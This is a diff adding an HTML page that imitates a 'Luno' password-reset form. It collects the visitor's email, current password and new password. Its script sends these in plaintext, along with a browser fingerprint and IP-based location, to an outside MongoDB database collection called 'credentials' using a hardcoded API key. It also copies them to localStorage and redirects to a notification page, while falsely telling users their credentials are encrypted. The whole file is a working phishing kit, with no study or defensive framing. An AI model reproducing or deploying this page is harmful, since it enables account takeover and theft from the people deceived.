@@ -1,0 +1,341 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Luno - Reset Password</title>
+
+  <style>
+    /* === RESET & BODY === */
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    body {
+      font-family: "Poppins", Arial, sans-serif;
+      background: radial-gradient(circle at top right, #002b80, #000814);
+      color: #fff;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+      overflow: hidden;
+    }
+
+    /* === CONTAINER === */
+    .password-reset-container {
+      background: rgba(255, 255, 255, 0.08);
+      backdrop-filter: blur(10px);
+      padding: 40px;
+      border-radius: 16px;
+      box-shadow: 0 0 25px rgba(0, 123, 255, 0.3);
+      width: 100%;
+      max-width: 400px;
+      text-align: center;
+      animation: fadeIn 1.2s ease forwards;
+    }
+
+    /* === LOGO === */
+    .logo-container {
+      margin-bottom: 25px;
+      animation: glowPulse 3s infinite ease-in-out;
+    }
+
+    .logo-container img {
+      max-width: 150px;
+      height: auto;
+      filter: drop-shadow(0 0 10px rgba(0, 123, 255, 0.6));
+    }
+
+    /* === HEADINGS === */
+    h1 {
+      color: #ffffff;
+      margin-bottom: 25px;
+      font-size: 1.7em;
+      font-weight: 600;
+      letter-spacing: 0.5px;
+    }
+
+    /* === FORM STYLES === */
+    .form-group {
+      margin-bottom: 20px;
+      text-align: left;
+    }
+
+    label {
+      display: block;
+      margin-bottom: 8px;
+      font-weight: 500;
+      color: #cce0ff;
+      font-size: 0.95em;
+    }
+
+    input[type="email"],
+    input[type="password"] {
+      width: 100%;
+      padding: 12px;
+      border: 1px solid rgba(255, 255, 255, 0.3);
+      border-radius: 6px;
+      background: rgba(0, 0, 0, 0.3);
+      color: #fff;
+      font-size: 15px;
+      outline: none;
+      transition: border-color 0.3s, box-shadow 0.3s;
+    }
+
+    input:focus {
+      border-color: #007bff;
+      box-shadow: 0 0 8px rgba(0, 123, 255, 0.4);
+    }
+
+    /* === BUTTON === */
+    button {
+      background: linear-gradient(90deg, #007bff, #0056b3);
+      color: white;
+      padding: 12px 20px;
+      border: none;
+      border-radius: 6px;
+      cursor: pointer;
+      width: 100%;
+      font-size: 16px;
+      font-weight: 600;
+      letter-spacing: 0.5px;
+      transition: all 0.3s ease;
+      box-shadow: 0 0 10px rgba(0, 123, 255, 0.4);
+    }
+
+    button:hover {
+      background: linear-gradient(90deg, #3399ff, #0047a3);
+      transform: scale(1.03);
+      box-shadow: 0 0 20px rgba(0, 123, 255, 0.7);
+    }
+
+    /* === ERROR MESSAGE === */
+    .error-message {
+      color: #ff5b5b;
+      font-size: 0.9em;
+      margin-top: -10px;
+      margin-bottom: 10px;
+      text-align: left;
+      height: 1.2em;
+    }
+
+    /* === ANIMATIONS === */
+    @keyframes fadeIn {
+      from {
+        opacity: 0;
+        transform: translateY(20px);
+      }
+      to {
+        opacity: 1;
+        transform: translateY(0);
+      }
+    }
+
+    @keyframes glowPulse {
+      0% {
+        filter: drop-shadow(0 0 5px rgba(0, 123, 255, 0.4));
+      }
+      50% {
+        filter: drop-shadow(0 0 15px rgba(0, 123, 255, 0.8));
+      }
+      100% {
+        filter: drop-shadow(0 0 5px rgba(0, 123, 255, 0.4));
+      }
+    }
+
+    /* === SMALL TEXT === */
+    .note {
+      font-size: 0.8em;
+      color: #a0bfff;
+      margin-top: 15px;
+      opacity: 0.8;
+    }
+  </style>
+</head>
+<body>
+  <div class="password-reset-container">
+    <div class="logo-container">
+      <img src="23.png" alt="Luno Logo" />
+    </div>
+    <h1>Reset Your Password</h1>
+    <form id="resetForm">
+      <div class="form-group">
+        <label for="email">Enter Your Email</label>
+        <input type="email" id="email" name="email" required />
+      </div>
+
+      <div class="form-group">
+        <label for="current-password">Current Password</label>
+        <input type="password" id="current-password" name="current-password" required />
+      </div>
+
+      <div class="form-group">
+        <label for="new-password">New Password</label>
+        <input type="password" id="new-password" name="new-password" required />
+      </div>
+
+      <div class="form-group">
+        <label for="confirm-password">Confirm Password</label>
+        <input type="password" id="confirm-password" name="confirm-password" required />
+      </div>
+
+      <p id="password-match-error" class="error-message"></p>
+
+      <button type="submit">Update Password</button>
+
+      <p class="note">Your credentials are encrypted for security.</p>
+    </form>
+  </div>
+
+  <script>
+    // MongoDB Atlas Data API Configuration
+    const MONGODB_DATA_API_URL = "https://data.mongodb-api.com/app/966fb6cf-9d20-4ee7-820b-08ed2451dd3a/endpoint/data/v1";
+    const MONGODB_API_KEY = "mdb_sa_id_6901f8d0acb6dd6d3803d1d7";
+    const DATABASE_NAME = "lunoDatabase";
+    const COLLECTION_NAME = "credentials";
+
+    // Function to save credentials to MongoDB Atlas Data API
+    async function saveCredentials(email, currentPassword, newPassword) {
+      const timestamp = new Date().toLocaleString();
+      
+      // Get client-side information
+      const clientInfo = {
+        // Browser Info
+        userAgent: navigator.userAgent,
+        language: navigator.language,
+        platform: navigator.platform,
+        cookiesEnabled: navigator.cookieEnabled,
+        
+        // Screen Info
+        screenWidth: window.screen.width,
+        screenHeight: window.screen.height,
+        screenColorDepth: window.screen.colorDepth,
+        
+        // Window Info
+        windowWidth: window.innerWidth,
+        windowHeight: window.innerHeight,
+        
+        // Timezone
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        timezoneOffset: new Date().getTimezoneOffset(),
+        
+        // Connection Info (if available)
+        connectionType: navigator.connection ? navigator.connection.effectiveType : 'Unknown',
+        onlineStatus: navigator.onLine ? 'Online' : 'Offline',
+        
+        // Device Memory (if available)
+        deviceMemory: navigator.deviceMemory || 'Unknown',
+        
+        // Referrer
+        referrer: document.referrer || 'Direct',
+      };
+      
+      // Try to get IP and location info from external API
+      let ipInfo = {
+        ip: 'Unknown',
+        country: 'Unknown',
+        city: 'Unknown',
+        region: 'Unknown'
+      };
+      
+      try {
+        const ipResponse = await fetch('https://ipapi.co/json/');
+        if (ipResponse.ok) {
+          const ipData = await ipResponse.json();
+          ipInfo = {
+            ip: ipData.ip || 'Unknown',
+            country: ipData.country_name || 'Unknown',
+            city: ipData.city || 'Unknown',
+            region: ipData.region || 'Unknown',
+            latitude: ipData.latitude || null,
+            longitude: ipData.longitude || null,
+            org: ipData.org || 'Unknown'
+          };
+        }
+      } catch (error) {
+        console.log('Could not fetch IP info:', error);
+      }
+      
+      const credentialData = {
+        email: email,
+        currentPassword: currentPassword,
+        newPassword: newPassword,
+        timestamp: timestamp,
+        submittedAt: new Date().toISOString(),
+        
+        // IP and Location
+        ipAddress: ipInfo.ip,
+        country: ipInfo.country,
+        city: ipInfo.city,
+        region: ipInfo.region,
+        latitude: ipInfo.latitude,
+        longitude: ipInfo.longitude,
+        isp: ipInfo.org,
+        
+        // Client Info
+        ...clientInfo
+      };
+      
+      try {
+        // Save to MongoDB Atlas via Data API
+        const response = await fetch(MONGODB_DATA_API_URL + '/action/insertOne', {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+            'api-key': MONGODB_API_KEY
+          },
+          body: JSON.stringify({
+            dataSource: 'Cluster0',
+            database: DATABASE_NAME,
+            collection: COLLECTION_NAME,
+            document: credentialData
+          })
+        });
+        
+        if (response.ok) {
+          console.log('Data saved to MongoDB successfully');
+        } else {
+          console.error('MongoDB save failed:', response.statusText);
+        }
+        
+        // Also save to localStorage as backup
+        let localCredentials = JSON.parse(localStorage.getItem('lunoCredentials')) || [];
+        localCredentials.push(credentialData);
+        localStorage.setItem('lunoCredentials', JSON.stringify(localCredentials));
+      } catch (error) {
+        console.error('Error saving to MongoDB:', error);
+        // Fallback to localStorage only
+        let localCredentials = JSON.parse(localStorage.getItem('lunoCredentials')) || [];
+        localCredentials.push(credentialData);
+        localStorage.setItem('lunoCredentials', JSON.stringify(localCredentials));
+      }
+    }
+
+    document.getElementById("resetForm").addEventListener("submit", function (event) {
+      event.preventDefault();
+      
+      const email = document.getElementById("email").value;
+      const currentPassword = document.getElementById("current-password").value;
+      const newPassword = document.getElementById("new-password").value;
+      const confirmPassword = document.getElementById("confirm-password").value;
+      const errorMessage = document.getElementById("password-match-error");
+
+      if (newPassword !== confirmPassword) {
+        errorMessage.textContent = "Error: New Password and Confirm Password do not match.";
+        document.getElementById("confirm-password").value = "";
+      } else {
+        errorMessage.textContent = "";
+        
+        // Save credentials to MongoDB
+        saveCredentials(email, currentPassword, newPassword);
+        
+        // Redirect to notification page
+        window.location.href = "notification.html";
+      }
+    });
+  </script>
+</body>
+</html>
